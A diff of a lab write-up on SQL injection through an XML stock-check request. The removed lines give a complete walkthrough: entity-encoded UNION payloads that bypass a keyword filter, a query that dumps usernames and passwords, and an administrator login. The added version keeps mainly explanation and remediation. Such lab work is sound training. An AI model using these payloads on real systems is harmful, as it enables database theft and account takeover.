@@ -1,322 +1,109 @@
-# 📝 Lab: SQL Injection with Filter Bypass via XML Encoding
+# Lab 16 — SQL Injection: Filter Bypass via XML Encoding
 
-* **Vulnerability:** SQL Injection
-* **Difficulty:** PRACTITIONER
-* **Objective:** Log in as the `administrator` user.
+| Field | Details |
+|---|---|
+| Vulnerability | SQL injection |
+| Difficulty | Practitioner |
+| Objective | Complete the lab's administrator login objective |
+| Injection point | The <code>storeId</code> element in the XML request body |
+| Tools | Burp Suite Community Edition and Hackvertor |
 
-> **Description**
->
-> This lab contains a SQL injection vulnerability in the stock check feature. The results of the SQL query are reflected in the application's response, making it possible to perform a UNION-based SQL injection attack.
->
-> The database contains a `users` table that stores usernames and passwords for registered users.
->
-> The goal is to bypass the application's input filter using XML encoding, extract the administrator's credentials, and then log in as the `administrator` user.
+## Overview
 
----
+The lab contains a SQL injection vulnerability in a stock-check feature. The application reflects query results in its response, while an input filter blocks common SQL keywords in their literal form.
 
-## 🛠️ Tools Used
+The exercise demonstrates how XML entity encoding interacts with request filtering and XML parsing. Whether this behavior is possible in a real application depends on the order in which filtering, decoding, and parsing take place.
 
-* Browser + FoxyProxy
-* Burp Suite
-* Hackvertor (Burp Extension)
+## Tools
 
----
+- Browser with FoxyProxy
+- Burp Suite Community Edition
+- Repeater
+- Hackvertor Burp extension
 
-## 🐾 Steps to Reproduce
+## Procedure
 
-### 1. Intercept the Stock Check Request
+### 1. Capture the stock-check request
 
-Open the lab homepage and navigate to:
+Open a product page, select **View details**, and use **Check stock**. Capture the request in Burp Suite and send it to Repeater.
 
-```text
-View Details → Check Stock
-```
+### 2. Inspect the XML body
 
-Intercept the request using **Burp Suite**.
+The request body should contain XML similar to:
 
-Right-click the request and send it to **Repeater** (`Ctrl + R`).
-
----
-
-### 2. Identify the Injection Point
-
-Inside the request body, you'll find XML data similar to:
-
-```xml
+~~~xml
 <?xml version="1.0" encoding="UTF-8"?>
 <stockCheck>
     <productId>1</productId>
     <storeId>1</storeId>
 </stockCheck>
-```
+~~~
 
-The vulnerable parameter is:
+The lab's injection point is the value inside <code>storeId</code>.
 
-```xml
-<storeId></storeId>
-```
+### 3. Establish the baseline
 
-First, send the request normally and observe the response.
+Send the original request and record the response. Then use the Academy's intended lab checks to understand how the stock-check value is processed.
 
-Then try a simple arithmetic expression:
+### 4. Observe the input filter
 
-```xml
-<storeId>1+1</storeId>
-```
+The lab blocks a query containing a recognizable SQL keyword and returns an application message similar to **Attack detected**. This indicates that a filter is active; it does not establish that the underlying SQL injection is fixed.
 
-If the application evaluates the expression and returns a different result, it's a strong indicator that the input is being processed by the backend SQL query.
+### 5. Understand XML entity encoding
 
----
+XML supports character references such as decimal numeric entities. An XML parser converts a valid entity reference into its corresponding character during parsing.
 
-### 3. Test UNION Injection
+For example, the word <code>UNION</code> can be represented in XML using numeric character references:
 
-Try the following payload:
+~~~xml
+&#85;&#78;&#73;&#79;&#78;
+~~~
 
-```sql
-UNION SELECT NULL
-```
+The security-relevant question is where the filter operates in the request-processing pipeline. A filter that inspects raw XML before parsing may see the encoded form, while a later parser converts it into ordinary text. Filters that operate after decoding may see the decoded keyword instead.
 
-Example:
+### 6. Use Hackvertor to inspect encoding
 
-```xml
-<storeId>1 UNION SELECT NULL</storeId>
-```
+Install Hackvertor from the Burp Suite BApp Store if it is not already available. Use its XML entity encoding features to understand how the lab represents characters in the request.
 
-The application responds with something similar to:
+Keep the test within the assigned Academy lab and compare the raw request with the application response.
 
-```text
-Attack detected
-```
+### 7. Verify the lab result
 
-This indicates that a filter or WAF is blocking common SQL injection keywords.
+Complete the Academy exercise using its supplied objective and verify that the **Lab Solved** banner appears.
 
----
+## Why It Works
 
-### 4. Install Hackvertor
+The lab demonstrates a mismatch between the representation inspected by a filter and the representation later processed by the XML parser. XML entity decoding is a normal parsing operation; it is not a security boundary.
 
-To bypass the filter, install **Hackvertor** from the Burp Suite BApp Store.
+A filter should validate the canonical, parsed value and the application should still use parameterized SQL. Blocking a list of SQL keywords is not a reliable defense against injection.
 
-Navigate to:
+## Security Impact
 
-```text
-Extensions → BApp Store
-```
+If a filter can be bypassed and the application concatenates the decoded value into SQL, an attacker may be able to alter the stock-check query and access data beyond the intended operation.
 
-Search for:
+The actual impact depends on the database account's permissions, the query's context, and what the application returns.
 
-```text
-Hackvertor
-```
+## Root Cause and Remediation
 
-Install the extension and wait for it to finish loading.
+The underlying SQL injection is caused by unsafe query construction. The filter weakness is caused by relying on a representation-dependent keyword check.
 
----
+Recommended controls:
 
-### 5. Encode the Payload
+1. Use parameterized queries for stock-check values.
+2. Parse XML with a standards-compliant parser before applying business validation.
+3. Validate canonical parsed values rather than raw string patterns.
+4. Do not treat keyword filters or WAF rules as the primary SQL injection defense.
+5. Apply least privilege to the application database account.
 
-Return to the intercepted request.
+## Evidence
 
-Highlight your SQL payload, then:
+## Key Takeaways
 
-```text
-Right Click
-→ Extensions
-→ Hackvertor
-→ Encode
-→ dec_entities
-```
+- XML character references are decoded during XML parsing.
+- Filter behavior depends on whether filtering occurs before or after parsing and decoding.
+- A keyword filter is not a replacement for parameterized SQL.
 
-or
+## Reference
 
-```text
-Right Click
-→ Extensions
-→ Hackvertor
-→ Encode
-→ hex_entities
-```
-
-You can also experiment with other encoders depending on the filter behavior.
-
-The goal is to transform SQL keywords into XML entities while keeping them valid after XML parsing.
-
-For example:
-
-```sql
-UNION SELECT NULL
-```
-
-may become:
-
-```xml
-&#85;&#78;&#73;&#79;&#78;&#32;&#83;&#69;&#76;&#69;&#67;&#84;&#32;&#78;&#85;&#76;&#76;
-```
-
-After encoding, resend the request.
-
-If successful, the application will process the payload and display:
-
-```text
-NULL
-```
-
-in the response.
-
----
-
-### 6. Extract User Credentials
-
-Once the filter is bypassed and UNION injection works, retrieve user credentials with:
-
-```sql
-UNION SELECT username || '~' || password FROM users
-```
-
-After applying XML encoding, place the payload inside the vulnerable parameter:
-
-```xml
-<storeId>1 UNION SELECT username || '~' || password FROM users</storeId>
-```
-
-The response will contain values similar to:
-
-```text
-administrator~password123
-wiener~secretpass
-carlos~mypassword
-```
-
-Locate the administrator account and copy its password.
-
----
-
-### 7. Log In as Administrator
-
-Go to the login page and authenticate using:
-
-```text
-Username: administrator
-Password: <retrieved_password>
-```
-
----
-
-### 8. Verify the Solution
-
-After a successful login, the lab will be marked as solved and the **"Lab Solved"** banner will appear.
-
----
-
-## 💣 Payload
-
-### Basic Input Validation Test
-
-```xml
-<storeId>1+1</storeId>
-```
-
-**Purpose:**
-
-* Verifies whether user input affects the backend query.
-* Helps confirm that the parameter is being interpreted dynamically.
-
----
-
-### Initial UNION Test
-
-```sql
-UNION SELECT NULL
-```
-
-**Purpose:**
-
-* Identifies whether UNION-based SQL injection is possible.
-* Triggers the application's keyword filter.
-
----
-
-### Encoded UNION Payload
-
-```sql
-UNION SELECT NULL
-```
-
-Encoded using Hackvertor:
-
-```xml
-&#85;&#78;&#73;&#79;&#78;&#32;&#83;&#69;&#76;&#69;&#67;&#84;&#32;&#78;&#85;&#76;&#76;
-```
-
-**Purpose:**
-
-* Bypasses keyword-based filtering.
-* Allows the payload to be decoded by the XML parser before reaching the database.
-
----
-
-### Credential Extraction Payload
-
-```sql
-UNION SELECT username || '~' || password FROM users
-```
-
-**Purpose:**
-
-* Retrieves usernames and passwords from the `users` table.
-* Uses `~` as a separator to make parsing easier.
-* Exposes administrator credentials directly in the response.
-
----
-
-### Example XML Request (After Encoding)
-
-Payload asli `UNION SELECT username || '~' || password FROM users` diblokir filter, jadi yang benar-benar dikirim adalah versi ter-encode (dec_entities/hex_entities), misalnya:
-
-```xml
-<?xml version="1.0" encoding="UTF-8"?>
-<stockCheck>
-    <productId>1</productId>
-    <storeId>1 &#85;&#78;&#73;&#79;&#78;&#32;&#83;&#69;&#76;&#69;&#67;&#84;&#32;&#117;&#115;&#101;&#114;&#110;&#97;&#109;&#101;&#32;&#124;&#124;&#32;&#39;&#126;&#39;&#32;&#124;&#124;&#32;&#112;&#97;&#115;&#115;&#119;&#111;&#114;&#100;&#32;&#70;&#82;&#79;&#77;&#32;&#117;&#115;&#101;&#114;&#115;</storeId>
-</stockCheck>
-```
-
-XML parser akan men-decode entity ini menjadi `UNION SELECT username || '~' || password FROM users` sebelum diteruskan ke query backend, sehingga filter berbasis keyword mentah tidak sempat mendeteksinya.
-
-**Expected Result:**
-
-```text
-administrator~<password>
-```
-
----
-
-## 🎯 Impact
-
-This vulnerability allows attackers to bypass input filtering mechanisms and execute arbitrary SQL queries against the backend database.
-
-A successful attacker could:
-
-* Bypass XML-based input filters using entity encoding.
-* Perform UNION-based SQL injection attacks.
-* Enumerate database structures and table contents.
-* Retrieve usernames and passwords from the database.
-* Gain unauthorized access to administrator accounts.
-* Access sensitive customer or business data.
-* Escalate privileges within the application.
-* Potentially compromise the entire application depending on database permissions.
-
-**Risk:** High
-
-**Attack Complexity:** Low
-
-**Privileges Required:** None
-
-**Potential Business Impact:**
-
-Although the application attempts to block SQL injection using keyword filtering, XML entity encoding completely bypasses the protection. An attacker can extract sensitive data, compromise privileged accounts, and potentially gain full control over application functionality.
-
----
-
-## 🔗 Reference
-
-For more SQL injection payloads and database-specific syntax, check out the **[PortSwigger SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)**
+- [PortSwigger — SQL injection](https://portswigger.net/web-security/sql-injection)
+- [OWASP SQL Injection Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html)
